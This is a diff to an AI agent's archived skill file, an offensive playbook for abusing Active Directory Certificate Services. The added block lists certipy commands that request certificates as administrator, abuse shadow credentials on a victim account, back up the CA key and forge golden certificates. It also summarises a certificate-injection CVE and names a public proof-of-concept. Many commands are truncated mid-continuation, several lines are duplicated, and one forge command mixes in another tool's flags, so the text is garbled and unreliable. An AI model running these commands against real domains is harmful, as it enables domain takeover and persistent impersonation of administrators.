@@ -1,10 +1,15 @@
 <!-- archived from /root/.hermes/skills/security/active-directory-certificate-services/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/active-directory-certificate-services/SKILL.md on 2026-10-21 -->
+
 ---
 name: active-directory-certificate-services
 description: >-
   AD Certificate Services attack playbook. Use when targeting misconfigured AD CS for privilege escalation via ESC1-ESC13 template abuse, NTLM relay to enrollment, CA officer abuse, and certificate-based persistence.
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/active-directory-certificate-services`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/active-directory-certificate-services/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/active-directory-certificate-services`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/active-directory-certificate-services/…')`，不要相对 `references/legacy/` 解析。
 
@@ -305,3 +310,36 @@ Targeting AD CS
 └── Already CA admin?
     └── Golden certificate for persistence (§11)
 ```
+
+## 壳层新增（2026-11-21 同步）
+
+certipy find -u user@domain.com -p password -dc-ip DC_IP -stdout
+certipy find -u user@domain.com -p password -dc-ip DC_IP -vulnerable -stdout
+ldapsearch -H ldap://DC_IP -D "user@domain.com" -w password \
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+  -template VulnTemplate -upn administrator@domain.com
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+  -template AnyPurposeTemplate -upn administrator@domain.com
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+certipy template -u user@domain.com -p password -template VulnTemplate \
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+  -template VulnTemplate -upn administrator@domain.com
+certipy template -u user@domain.com -p password -template VulnTemplate \
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+  -template User -upn administrator@domain.com
+certipy ca -u user@domain.com -p password -ca CA-NAME -dc-ip DC_IP \
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+  -template SubCA -upn administrator@domain.com
+certipy ca -u user@domain.com -p password -ca CA-NAME -dc-ip DC_IP \
+certipy req -u user@domain.com -p password -ca CA-NAME -target CA_HOST \
+certipy shadow auto -u attacker@domain.com -p pass -account victim -dc-ip DC_IP
+certipy req -u user@domain.com -p pass -ca CA-NAME -target CA_HOST \
+certipy ca -backup -u admin@domain.com -p password -ca CA-NAME -target CA_HOST
+certipy forge -ca-pfx ca.pfx -upn administrator@domain.com -subject "CN=Administrator,CN=Users,DC=domain,DC=com"
+  --SubjectAltName "administrator@domain.com" --NewCertPath forged.pfx --NewCertPassword "pass"
+## 12. 2026-10 新增：CVE-2025-27740 SKI 注入公开 PoC
+补丁前企业 CA 采信 CSR 自带 `SubjectKeyIdentifier` 而非按公钥重算；SKI 属 2022 Certifried 硬化后的强映射（`altSecurityIdentities: X509:<SKI>…`）。低权域用户提交「受害者 SKI + 自己公钥」的 client-auth CSR → CA 签发你的私钥 / 受害者的 SKI → 走 Schannel 映射的服务（IIS、WinRM-HTTPS）把你当受害者认证。
+- 脆弱样本 Server 2025 GA `26100.1742`（`certsrv.exe 10.0.26100.1591`）；修复 KB5055523 / build `26100.3775`；CVSS 8.8。
+- 公开 PoC：`Dannners/CVE-2025-27740_POC`（`poc_cve_2025_27740.py`，2026-10 放出）；PKINIT 路径有额外限制，Schannel 路径直通。
+- 检查：`certipy find -u <u>@<d> -p <p> -dc-ip <ip> -vulnerable` 看哪些模板允许 client auth 且带 SKI 映射。
